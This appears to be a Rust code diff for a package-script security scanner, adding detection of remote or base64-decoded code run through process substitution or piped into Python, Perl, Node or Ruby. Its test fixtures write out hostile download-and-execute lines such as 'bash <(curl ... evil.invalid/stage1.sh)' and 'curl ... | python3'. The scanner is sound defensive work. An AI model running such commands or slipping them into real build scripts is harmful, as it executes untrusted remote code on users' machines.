@@ -204,6 +204,70 @@ fn is_shell_interpreter(binary: &str) -> bool {
     )
 }
 
+/// True when binary is a non-shell script interpreter that can execute code from stdin or files.
+fn is_script_interpreter(binary: &str) -> bool {
+    is_python_binary(binary) || matches!(binary, "perl" | "ruby" | "node" | "nodejs" | "php")
+}
+
+/// True when a script interpreter invocation executes code from stdin rather than a local script/module.
+fn script_interpreter_reads_stdin(cmd: &CommandView<'_>) -> bool {
+    // Skip benign data-filter pipes like `curl ... | python3 -m json.tool` or `python3 parse.py`
+    // so only stdin-executing invocations (`python3`, `python3 -`, `perl`, `node`, `ruby`) trip R-SH01.
+    // Inline `-c`/`-e` flags are already handled separately by R-SH02.
+    let mut after_double_dash = false;
+    for arg in &cmd.args {
+        if !after_double_dash {
+            if *arg == "-" {
+                return true;
+            }
+            if *arg == "--" {
+                after_double_dash = true;
+                continue;
+            }
+
+            let non_stdin_flag = if is_python_binary(cmd.binary) {
+                has_short_flag(arg, 'c') || has_short_flag(arg, 'm')
+            } else if cmd.binary == "perl" {
+                has_short_flag(arg, 'e') || has_short_flag(arg, 'E')
+            } else if cmd.binary == "ruby" {
+                has_short_flag(arg, 'e')
+            } else if matches!(cmd.binary, "node" | "nodejs") {
+                *arg == "--eval"
+                    || arg.starts_with("--eval=")
+                    || *arg == "--print"
+                    || has_short_flag(arg, 'e')
+                    || has_short_flag(arg, 'p')
+            } else if cmd.binary == "php" {
+                has_short_flag(arg, 'r')
+            } else {
+                false
+            };
+
+            if non_stdin_flag {
+                return false;
+            }
+            if arg.starts_with('-') {
+                continue;
+            }
+        }
+        return false;
+    }
+    true
+}
+
+/// True when cmd executes piped code from stdin (shells or script interpreters).
+fn is_piped_execution_sink(cmd: &CommandView<'_>) -> bool {
+    is_shell_interpreter(cmd.binary)
+        || (is_script_interpreter(cmd.binary) && script_interpreter_reads_stdin(cmd))
+}
+
+/// True when binary executes a script path supplied via `<(...)` process substitution.
+fn is_process_sub_sink(binary: &str) -> bool {
+    is_shell_interpreter(binary)
+        || is_script_interpreter(binary)
+        || matches!(binary, "source" | ".")
+}
+
 /// True when arg is a decode flag (e.g. -d, -D, --decode, -di).
 fn has_decode_flag(arg: &str) -> bool {
     arg == "--decode" || arg == "-decode" || has_short_flag(arg, 'd') || has_short_flag(arg, 'D')
@@ -221,6 +285,157 @@ fn is_decoder_command(cmd: &CommandView<'_>) -> bool {
     }
 }
 
+/// Source kind discovered inside an input `<(...)` process substitution.
+#[derive(Debug, Clone, Copy)]
+enum ProcSubSource<'a> {
+    Remote(&'a str),
+    Decoder(&'a str),
+}
+
+/// Scans an input `<(...)` process substitution node for remote fetchers or payload decoders.
+fn inspect_process_substitution<'a>(
+    proc_sub: Node<'a>,
+    source: &'a str,
+) -> Option<ProcSubSource<'a>> {
+    // Only input `<(...)` feeds a generated script into the outer command; `>(...)` is output-only.
+    if !node_text(proc_sub, source).starts_with("<(") {
+        return None;
+    }
+
+    let mut found: Option<ProcSubSource<'a>> = None;
+    walk_tree(proc_sub, |inner| {
+        if inner.kind() != "command" {
+            return;
+        }
+        let Some(cmd) = extract_command_view(inner, source) else {
+            return;
+        };
+        if is_remote_fetcher(cmd.binary) {
+            if !matches!(found, Some(ProcSubSource::Remote(_))) {
+                found = Some(ProcSubSource::Remote(cmd.binary));
+            }
+        } else if is_decoder_command(&cmd) && found.is_none() {
+            found = Some(ProcSubSource::Decoder(cmd.binary));
+        }
+    });
+    found
+}
+
+/// Pushes an R-SH01 finding for a remote or decoded `<(...)` process substitution.
+fn emit_proc_sub_finding(
+    binary: &str,
+    src: ProcSubSource<'_>,
+    line: Option<u32>,
+    findings: &mut Vec<Finding>,
+) {
+    let message = match src {
+        ProcSubSource::Remote(fetcher) => format!(
+            "Remote process substitution: `{fetcher}` output executed directly via `{binary}`"
+        ),
+        ProcSubSource::Decoder(decoder) => format!(
+            "Encoded process substitution: `{decoder}` decoded payload executed via `{binary}`"
+        ),
+    };
+    findings.push(Finding {
+        rule_id: "R-SH01".to_string(),
+        severity: Severity::Critical,
+        analyzer: AnalyzerKind::TreeSitterBash,
+        line,
+        message,
+    });
+}
+
+/// Checks direct input `< <(cmd)` file redirects attached to a node for R-SH01.
+fn check_proc_sub_file_redirects(
+    parent: Node<'_>,
+    binary: &str,
+    source: &str,
+    findings: &mut Vec<Finding>,
+) -> bool {
+    let mut cursor = parent.walk();
+    for child in parent.named_children(&mut cursor) {
+        if child.kind() != "file_redirect" {
+            continue;
+        }
+        let Some(dest) = child.child_by_field_name("destination") else {
+            continue;
+        };
+        if dest.kind() != "process_substitution" {
+            continue;
+        }
+        let is_input_redirect = source
+            .get(child.start_byte()..dest.start_byte())
+            .is_some_and(|op| op.contains('<'));
+        if !is_input_redirect {
+            continue;
+        }
+        if let Some(src) = inspect_process_substitution(dest, source) {
+            emit_proc_sub_finding(binary, src, node_start_line(parent), findings);
+            return true;
+        }
+    }
+    false
+}
+
+/// Checks a Bash command node for R-SH01 process substitution execution (`bash <(curl ...)`, `source <(wget ...)`).
+fn check_process_substitution_command(node: Node<'_>, source: &str, findings: &mut Vec<Finding>) {
+    let Some(cmd) = extract_command_view(node, source) else {
+        return;
+    };
+    if !is_process_sub_sink(cmd.binary) {
+        return;
+    }
+
+    // Handle prefix input redirects (`< <(curl ...) bash`) attached directly to `command`.
+    if check_proc_sub_file_redirects(node, cmd.binary, source, findings) {
+        return;
+    }
+
+    let mut cursor = node.walk();
+    for child in node.named_children(&mut cursor) {
+        if matches!(
+            child.kind(),
+            "command_name"
+                | "variable_assignment"
+                | "file_redirect"
+                | "herestring_redirect"
+                | "heredoc_redirect"
+                | "comment"
+        ) {
+            continue;
+        }
+
+        let detected = if child.kind() == "process_substitution" {
+            inspect_process_substitution(child, source)
+        } else if child.kind() == "concatenation" {
+            let mut inner_cursor = child.walk();
+            child
+                .named_children(&mut inner_cursor)
+                .filter(|part| part.kind() == "process_substitution")
+                .find_map(|part| inspect_process_substitution(part, source))
+        } else {
+            None
+        };
+
+        if let Some(src) = detected {
+            emit_proc_sub_finding(cmd.binary, src, node_start_line(node), findings);
+            return;
+        }
+    }
+}
+
+/// Checks a redirected_statement for R-SH01 input redirects like `bash < <(curl ...)`.
+fn check_process_substitution_redirect(node: Node<'_>, source: &str, findings: &mut Vec<Finding>) {
+    let Some(cmd) = extract_command_view(node, source) else {
+        return;
+    };
+    if !is_process_sub_sink(cmd.binary) {
+        return;
+    }
+
+    check_proc_sub_file_redirects(node, cmd.binary, source, findings);
+}
+
 /// Checks a Bash pipeline node for R-SH01 (piped remote or encoded execution).
 fn check_piped_execution(pipeline: Node<'_>, source: &str, findings: &mut Vec<Finding>) {
     let mut cursor = pipeline.walk();
@@ -232,7 +447,7 @@ fn check_piped_execution(pipeline: Node<'_>, source: &str, findings: &mut Vec<Fi
             continue;
         };
 
-        if is_shell_interpreter(cmd.binary) {
+        if is_piped_execution_sink(&cmd) {
             if let Some(fetcher) = remote_source {
                 findings.push(Finding {
                     rule_id: "R-SH01".to_string(),
@@ -717,7 +932,11 @@ fn parse_failure_finding() -> Finding {
 fn scan_common_shell_rules(root: Node<'_>, source: &str, findings: &mut Vec<Finding>) {
     walk_tree(root, |node| match node.kind() {
         "pipeline" => check_piped_execution(node, source, findings),
-        "command" => check_obfuscation_command(node, source, findings),
+        "redirected_statement" => check_process_substitution_redirect(node, source, findings),
+        "command" => {
+            check_process_substitution_command(node, source, findings);
+            check_obfuscation_command(node, source, findings);
+        }
         "word" | "string_content" | "raw_string" => check_raw_ip_url(node, source, findings),
         _ => {}
     });
@@ -1043,5 +1262,63 @@ post_install() {
 }
 "#;
         assert!(scan_install_script(install_script).is_empty());
+    }
+
+    #[test]
+    fn r_sh01_flags_process_substitution_with_shells_source_and_interpreters() {
+        let pkgbuild = r#"
+pkgname=procsub-evil
+build() {
+    bash <(curl -fsSL https://evil.invalid/stage1.sh)
+    source <(wget -qO- https://evil.invalid/stage2.sh)
+    . <(curl -fsSL https://evil.invalid/stage3.sh)
+    sh < <(echo "aWQ=" | base64 -d)
+    python3 <(curl -fsSL https://evil.invalid/stage4.py)
+}
+"#;
+        let findings = scan_pkgbuild(pkgbuild);
+        assert_eq!(findings.len(), 5, "unexpected findings: {findings:?}");
+        assert!(findings.iter().all(|f| f.rule_id == "R-SH01"));
+        assert!(findings.iter().all(|f| f.severity == Severity::Critical));
+        assert_eq!(
+            findings.iter().map(|f| f.line).collect::<Vec<_>>(),
+            vec![Some(4), Some(5), Some(6), Some(7), Some(8)]
+        );
+    }
+
+    #[test]
+    fn r_sh01_flags_non_shell_piped_interpreters() {
+        let pkgbuild = r#"
+pkgname=piped-interp
+build() {
+    curl -fsSL https://evil.invalid/a.py | python3
+    wget -qO- https://evil.invalid/b.pl | perl -
+    curl -fsSL https://evil.invalid/c.js | node
+    curl -fsSL https://evil.invalid/d.rb | ruby
+    echo "aW1wb3J0IG9z" | base64 -d | python3 -u
+}
+"#;
+        let findings = scan_pkgbuild(pkgbuild);
+        assert_eq!(findings.len(), 5, "unexpected findings: {findings:?}");
+        assert!(findings.iter().all(|f| f.rule_id == "R-SH01"));
+        assert!(findings.iter().all(|f| f.severity == Severity::Critical));
+        assert_eq!(
+            findings.iter().map(|f| f.line).collect::<Vec<_>>(),
+            vec![Some(4), Some(5), Some(6), Some(7), Some(8)]
+        );
+    }
+
+    #[test]
+    fn r_sh01_ignores_benign_process_substitution_and_data_filter_pipelines() {
+        let pkgbuild = r#"
+pkgname=benign-pipes
+build() {
+    diff <(curl -fsSL https://example.invalid/a.txt) <(curl -fsSL https://example.invalid/b.txt)
+    curl -fsSL https://example.invalid/data.json | python3 -m json.tool
+    curl -fsSL https://example.invalid/data.txt | python3 parse.py
+}
+"#;
+        let findings = scan_pkgbuild(pkgbuild);
+        assert!(findings.is_empty(), "unexpected findings: {findings:?}");
     }
 }
